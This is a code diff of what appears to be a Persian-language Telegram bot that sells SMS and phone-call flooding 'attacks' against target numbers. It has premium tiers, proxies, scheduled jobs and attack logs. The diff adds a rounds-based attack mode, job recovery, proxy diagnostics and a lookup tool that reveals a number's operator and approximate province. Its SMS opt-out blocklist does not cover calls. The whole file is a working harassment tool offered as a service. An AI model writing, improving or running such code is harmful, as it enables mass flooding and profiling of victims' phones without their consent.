-             f"تیکت باز: {t['tickets']:,}",
+             f"تیکت باز: {t['tickets']:,}\nرم: {rss_mb()}MB\nپروکسی زنده: {PROXIES.alive()}",
              kb([btn("تازه‌سازی", "a:monitor", "primary")], panel))
     elif data == "a:health":
         edit(cid, mid, health_panel(store.top(8, True), store.top(8, False)),
@@ -899,7 +986,7 @@ def admin_route(cid, mid, uid, data):
             with open(store.path, "rb") as f:
                 bot.send_document(cid, f, caption="نسخه پشتیبان")
         except Exception as e:
-            send(cid, f"خطا: <code>{e}</code>")
+            send(cid, f"خطا: <code>{esc(e)}</code>")
 
 
 def users_page(cid, mid, page):
@@ -909,7 +996,7 @@ def users_page(cid, mid, page):
     lines = [f"<b>کاربران</b> │ صفحه {page + 1}", SEP]
     for u in ch:
         mk = "مسدود" if u["is_blocked"] else ("ویژه" if u.get("plan") == "premium" else "رایگان")
-        lines.append(f"{DOT} <code>{u['id']}</code> │ {u['first_name'] or '—'} │ {mk}")
+        lines.append(f"{DOT} <code>{u['id']}</code> │ {esc(u['first_name'] or '—')} │ {mk}")
     if not ch:
         lines.append("خالی")
     nav = []
@@ -919,40 +1006,42 @@ def users_page(cid, mid, page):
         nav.append(btn("بعدی", f"a:users:{page + 1}", "primary"))
     rows = [nav] if nav else []
     rows.append(back("admin", "➜ بـازگـشـت به پنل"))
-    edit(cid, mid, "\n".join(rows and lines), kb(*rows))
+    edit(cid, mid, "\n".join(lines), kb(*rows))
 
 
 # ── حمله ──
-def launch(cid, mid, uid, target, lv, md, kind, val, announce=True):
+def launch(cid, mid, uid, target, lv, md, kind, val, announce=True, job_id=None):
     if not target or not lv or not md:
         edit(cid, mid, "اطلاعات ناقص است. از ابتدا شروع کنید.", kb(back("attack")))
-        return
+        return None
     if running(uid) >= max_run(uid):
         edit(cid, mid, "به سقف عملیات همزمان رسیده‌اید.", kb(back()))
-        return
+        return None
     rem = COOLDOWN - (time.time() - LAST.get(uid, 0))
     if rem > 0 and not is_owner(uid) and announce:
         edit(cid, mid, f"{rem:.0f} ثانیه دیگر تلاش کنید.", kb(back()))
-        return
+        return None
     if not premium(uid):
         if lv != "weak" or md != "SMS":
             edit(cid, mid, "این ترکیب مخصوص نسخه ویژه است.", kb(back()))
-            return
+            return None
         if (store.quota(uid) or 0) <= 0:
             edit(cid, mid, "سهمیه امروز تمام شد.", kb(back()))
-            return
+            return None
 
     target = normalize_phone(target)
     if md != "CALL" and store.blocked(target):
         edit(cid, mid, blocked(target), kb(back()))
-        return
+        return None
+    if not premium(uid) and not store.consume(uid):
+        edit(cid, mid, "سهمیه امروز تمام شد.", kb(back()))
+        return None
 
     tok = secrets.token_hex(4)
-    e = Engine(target, md, lv, uid, duration=val if kind == "d" else None,
-               amount=val if kind == "c" else None)
-    ACTIVE[tok] = e
-    LAST[uid] = time.time()
-    store.consume(uid)
+    e = Engine(target, md, lv, uid, method=kind, value=val if kind != "i" else None)
+    with LOCK:
+        ACTIVE[tok] = e
+        LAST[uid] = time.time()
     pop(uid)
 
     stop_kb = kb([btn("✕ تـوقـف", f"stop:{tok}", "danger")])
@@ -973,11 +1062,15 @@ def launch(cid, mid, uid, target, lv, md, kind, val, announce=True):
                     continue
                 if e.phase == "probe":
                     interval = 1.5
+                elif e.method == "r":
+                    interval = 2.0
                 elif e.amount:
                     interval = 1.0 if (e.amount or 0) <= 30 else 2.5
-                else:
-                    d = e.duration or 0
+                elif e.duration:
+                    d = e.duration
                     interval = 1.0 if d <= 60 else 3.0 if d <= 300 else 10.0
+                else:
+                    interval = 3.0
                 now = time.monotonic()
                 if now - last < interval:
                     time.sleep(0.35)
@@ -1019,12 +1112,18 @@ def launch(cid, mid, uid, target, lv, md, kind, val, announce=True):
             e.finished.set()
         try:
             if r:
-                store.log_attack(uid, target, md, lv, int(r.get("elapsed") or 0),
+                store.log_attack(uid, target, md, lv, kind, int(r.get("elapsed") or 0),
                                  r.get("sent", 0), r.get("failed", 0),
                                  r.get("limited", 0), r.get("calls", 0))
         except Exception:
             log.exception("log %s", tok)
-        ACTIVE.pop(tok, None)
+        if job_id:
+            try:
+                store.job_status(job_id, "done" if r and r.get("attempts") else "failed")
+            except Exception:
+                log.exception("job %s", job_id)
+        with LOCK:
+            ACTIVE.pop(tok, None)
         time.sleep(1.3)
         tgt = box.get("mid") or mid
         try:
@@ -1036,7 +1135,10 @@ def launch(cid, mid, uid, target, lv, md, kind, val, announce=True):
                 return
             reason = (f"عملیات متوقف شد — {e.abort_reason}" if e.abort_reason
                       else "عملیات متوقف شد" if e.stopped else "عملیات به پایان رسید")
-            edit(cid, tgt, report(r, reason), kb(back()))
+            d = e.diag()
+            tail = (f"\n{SEP}\n{DOT} کد پاسخ: {esc(d['codes'] or '—')}\n"
+                    f"{DOT} خطا: {esc(d['excs'] or '—')}\n{DOT} رم: {d['rss']}MB")
+            edit(cid, tgt, report(r, reason) + tail, kb(back()))
         except Exception:
             log.exception("report %s", tok)
 
@@ -1045,22 +1147,20 @@ def launch(cid, mid, uid, target, lv, md, kind, val, announce=True):
 
     threading.Thread(target=wrap, daemon=True).start()
     threading.Thread(target=run, daemon=True).start()
+    return tok
 
 
 def job_handler(job):
     uid = job["user_id"]
-    kind = "c" if job["amount"] else "d"
-    val = job["amount"] or job["duration"]
-    msg = send(uid, f"<b>زمان‌بندی فعال شد</b>\n\n{DOT} هدف: <code>{job['target']}</code>")
+    kind = job.get("method") or ("c" if job["amount"] else "t")
+    val = job.get("rounds") or job.get("amount") or job.get("duration") or 0
+    msg = send(uid, f"<b>زمان‌بندی فعال شد</b>\n\n{DOT} هدف: <code>{esc(job['target'])}</code>")
     if not msg.get("ok"):
         store.job_status(job["id"], "failed")
         return
-    try:
-        launch(uid, msg["result"]["message_id"], uid, job["target"], job["level"],
-               job["mode"], kind, val, announce=False)
-        store.job_status(job["id"], "done")
-    except Exception:
-        log.exception("job %s", job["id"])
+    tok = launch(uid, msg["result"]["message_id"], uid, job["target"], job["level"],
+                 job["mode"], kind, val, announce=False, job_id=job["id"])
+    if not tok:
         store.job_status(job["id"], "failed")
 
 
@@ -1083,7 +1183,7 @@ def run_health_test(cid, mid, uid, number):
             lines = [f"<b>نتیجه تست</b>\n{SEP}", f"{DOT} بررسی‌شده: {h.done:,}",
                      f"{CHECK} سالم: {h.ok:,}", f"{LIM} محدود: {h.limited:,}",
                      f"{CROSS} مرده: {h.dead:,}", SEP, "<b>نمونه مرده‌ها</b>"]
-            lines += [f"{DOT} {n}" for n in dead[:12]] or ["ندارد"]
+            lines += [f"{DOT} {esc(n)}" for n in dead[:12]] or ["ندارد"]
             edit(cid, mid, "\n".join(lines),
                  kb([btn("پاکسازی مرده‌ها", "a:purge", "danger")], back("admin")))
         except Exception:
@@ -1128,7 +1228,7 @@ def on_any(m: types.Message):
         send(cid, *ask_method(t, premium(uid)))
         return
 
-    if step in ("count", "duration"):
+    if step in ("count", "duration", "rounds"):
         if not text.isdigit():
             send(cid, "عدد بفرستید یا از دکمه‌ها استفاده کنید.")
             return
@@ -1137,7 +1237,12 @@ def on_any(m: types.Message):
             if not MIN_DURATION <= n <= MAX_DURATION:
                 send(cid, f"مقدار باید بین {MIN_DURATION} و {MAX_DURATION} باشد.")
                 return
-            merge(uid, kind="d", value=n)
+            merge(uid, kind="t", value=n)
+        elif step == "rounds":
+            if not 1 <= n <= MAX_ROUNDS:
+                send(cid, f"عدد بین ۱ و {MAX_ROUNDS} بفرستید.")
+                return
+            merge(uid, kind="r", value=n)
         else:
             if not 1 <= n <= MAX_COUNT:
                 send(cid, f"عدد بین ۱ و {MAX_COUNT} بفرستید.")
@@ -1151,6 +1256,27 @@ def on_any(m: types.Message):
             merge(uid, step="confirm")
             body, k = confirm(st2["target"], st2["level"], st2["mode"], st2["kind"], n)
             send(cid, body, k)
+        return
+
+    if step in ("tool_look", "tool_fmt", "tool_chk"):
+        if not is_valid_phone(text):
+            send(cid, "شماره معتبر نیست. نمونه: <code>09123456789</code>")
+            return
+        r = lookup_number(text)
+        if step == "tool_chk":
+            hit = store.blocked(r["number"])
+            send(cid, f"<code>{r['number']}</code>\n" +
+                 ("<b>در فهرست غیرفعال است</b>" if hit else "در فهرست غیرفعال نیست"), kb(back("tools")))
+            return
+        if step == "tool_fmt":
+            body = "\n".join(f"{DOT} <code>{v}</code>" for v in r["variants"])
+            send(cid, f"<b>فرمت‌های شماره</b>\n{SEP}\n{body}", kb(back("tools")))
+            return
+        body = (f"<b>شناسایی شماره</b>\n{SEP}\n{DOT} شماره: <code>{r['number']}</code>\n"
+                f"{DOT} اپراتور: <b>{esc(r['operator'])}</b>\n"
+                f"{DOT} استان تقریبی: <b>{esc(r['province'])}</b>\n"
+                f"{DOT} وضعیت: {'غیرفعال' if store.blocked(r['number']) else 'آزاد'}")
+        send(cid, body, kb(back("tools")))
         return
 
     if step == "bl":
@@ -1169,7 +1295,7 @@ def on_any(m: types.Message):
 def support_msg(m: types.Message, uid: int):
     tid = store.new_ticket(uid)
     k = kb([btn("پاسخ", f"t:r:{tid}:{uid}", "primary")])
-    head = f"<b>تیکت #{tid}</b>\n{DOT} کاربر: {m.from_user.first_name or '—'}\n{DOT} شناسه: <code>{uid}</code>"
+    head = f"<b>تیکت #{tid}</b>\n{DOT} کاربر: {esc(m.from_user.first_name or '—')}\n{DOT} شناسه: <code>{uid}</code>"
     for o in OWNER_IDS:
         send(o, head, k)
         copy_to(o, m.chat.id, m.message_id)
@@ -1180,11 +1306,12 @@ def support_msg(m: types.Message, uid: int):
 def reply_msg(m: types.Message, uid: int, st: dict):
     tgt, tid = st.get("to"), st.get("ticket")
     send(tgt, f"<b>پاسخ پشتیبانی</b>\n{DOT} تیکت <code>{tid}</code>")
-    copy_to(tgt, m.chat.id, m.message_id)
-    if tid:
+    r = copy_to(tgt, m.chat.id, m.message_id)
+    if tid and r.get("ok"):
         store.close_ticket(int(tid))
     pop(uid)
-    send(m.chat.id, f"{CHECK} پاسخ ارسال شد.", kb(back("admin")))
+    send(m.chat.id, f"{CHECK} پاسخ ارسال شد." if r.get("ok") else "ارسال پاسخ ناموفق بود.",
+         kb(back("admin")))
 
 
 def admin_text(m: types.Message, uid: int, step: str, text: str, st: dict):
@@ -1225,7 +1352,7 @@ def admin_text(m: types.Message, uid: int, step: str, text: str, st: dict):
         return
     if step == "dm_text":
         pop(uid)
-        r = send(int(st["to"]), f"<b>پیام مدیریت</b>\n\n{text}")
+        r = send(int(st["to"]), f"<b>پیام مدیریت</b>\n\n{esc(text)}")
         if r.get("ok"):
             store.add_sent(int(st["to"]), r["result"]["message_id"], "dm")
         send(cid, "ارسال شد." if r.get("ok") else "ناموفق.")
@@ -1272,8 +1399,9 @@ def admin_text(m: types.Message, uid: int, step: str, text: str, st: dict):
             send(cid, "کاربری یافت نشد.")
             return
         for u in found[:5]:
-            send(cid, f"<code>{u['id']}</code>\n{u['first_name'] or '—'}\n@{u['username'] or '—'}\n"
-                      f"وضعیت: {u.get('plan') or 'free'}\nحملات: {u['total_attacks']}")
+            send(cid, f"<code>{u['id']}</code>\n{esc(u['first_name'] or '—')}\n"
+                      f"@{esc(u['username'] or '—')}\nوضعیت: {esc(u.get('plan') or 'free')}\n"
+                      f"حملات: {u['total_attacks']}")
         return
     if step in ("bl_add", "bl_del"):
         if not is_valid_phone(text):
@@ -1302,7 +1430,8 @@ def health_server():
         def do_GET(self):
             b = json.dumps({"bot": BRAND, "version": VERSION, "status": "ok",
                             "uptime": int(time.time() - START_TS),
-                            "endpoints": len(ALL_APIS), "active": len(ACTIVE)}).encode()
+                            "endpoints": len(ALL_APIS), "active": len(ACTIVE),
+                            "rss": rss_mb(), "proxies": PROXIES.alive()}).encode()
             self.send_response(200)
             self.send_header("Content-Type", "application/json")
             self.send_header("Content-Length", str(len(b)))
@@ -1327,6 +1456,7 @@ def bootstrap():
             types.BotCommand("start", "منوی اصلی"),
             types.BotCommand("cancel", "توقف عملیات"),
             types.BotCommand("stats", "آمار من"),
+            types.BotCommand("diag", "تست سرویس‌ها"),
             types.BotCommand("id", "شناسه من"),
         ])
     except Exception:
@@ -1334,7 +1464,11 @@ def bootstrap():
 
 
 def main():
-    log.info("%s %s │ owners=%s │ endpoints=%s", BRAND, VERSION, OWNER_IDS, len(ALL_APIS))
+    log.info("%s %s │ owners=%s │ endpoints=%s │ proxies=%s",
+             BRAND, VERSION, OWNER_IDS, len(ALL_APIS), PROXIES.alive())
+    n = store.recover_jobs()
+    if n:
+        log.info("recovered %s stuck jobs", n)
     threading.Thread(target=purge, daemon=True).start()
     health_server()
     bootstrap()
